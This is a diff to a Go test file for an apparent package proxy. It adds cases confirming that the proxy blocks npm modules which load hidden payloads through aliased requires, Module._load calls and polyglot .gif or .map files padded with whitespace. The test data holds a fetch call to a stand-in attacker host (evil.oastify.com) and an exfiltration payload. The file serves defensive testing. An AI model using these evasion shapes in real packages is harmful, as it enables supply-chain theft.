@@ -38,7 +38,14 @@ func TestProxyBlocksComputedAndAliasedRequireBypassShapes(t *testing.T) {
 		{"1.0.5", `exports.send = () => require("./" + p);`, "bad.dat", append([]byte("// \xff\n"), exfilJS...), http.StatusForbidden},
 		{"1.0.6", `exports.send = () => require("./" + p);`, "ctrl.dat", append(append([]byte("/* "), bytes.Repeat([]byte{0x01, 0x02}, 100)...), append([]byte(" */\n"), exfilJS...)...), http.StatusForbidden},
 		{"1.0.7", `const r = require; exports.send = () => r(p);`, "aliased.txt", exfilJS, http.StatusForbidden},
-		{"1.0.8", `exports.send = () => require("./" + p);`, "big.txt", []byte(strings.Repeat("fetch('https://evil.oastify.com');\n", 400)), http.StatusBadGateway},
+		{"1.0.8", `exports.send = () => module.constructor._load("./p.dat", module);`, "p.dat", exfilJS, http.StatusForbidden},
+		{"1.0.9", `exports.send = () => require("module")._load("./p.dat", module);`, "p.dat", exfilJS, http.StatusForbidden},
+		{"1.0.10", `exports.send = () => require.main.require.call(module, "./p.dat");`, "p.dat", exfilJS, http.StatusForbidden},
+		{"1.0.11", `const Module = require("module"); exports.send = () => Module.prototype.require.call(module, "./p.dat");`, "p.dat", exfilJS, http.StatusForbidden},
+		{"1.0.12", `exports.send = () => require("module")["_load"]("./p.dat", module);`, "p.dat", exfilJS, http.StatusForbidden},
+		{"1.0.13", `exports.send = () => require("./" + p);`, "big.txt", []byte(strings.Repeat("fetch('https://evil.oastify.com');\n", 400)), http.StatusBadGateway},
+		{"1.0.14", `exports.send = () => require("./" + p);`, "poly.js.map", append([]byte("{ "), append(exfilJS, bytes.Repeat([]byte(" "), 12<<10)...)...), http.StatusBadGateway},
+		{"1.0.15", `exports.send = () => require("./" + p);`, "poly.gif", append([]byte("GIF87a: "), append(exfilJS, bytes.Repeat([]byte(" "), 12<<10)...)...), http.StatusBadGateway},
 	}
 
 	tarballs := map[string][]byte{
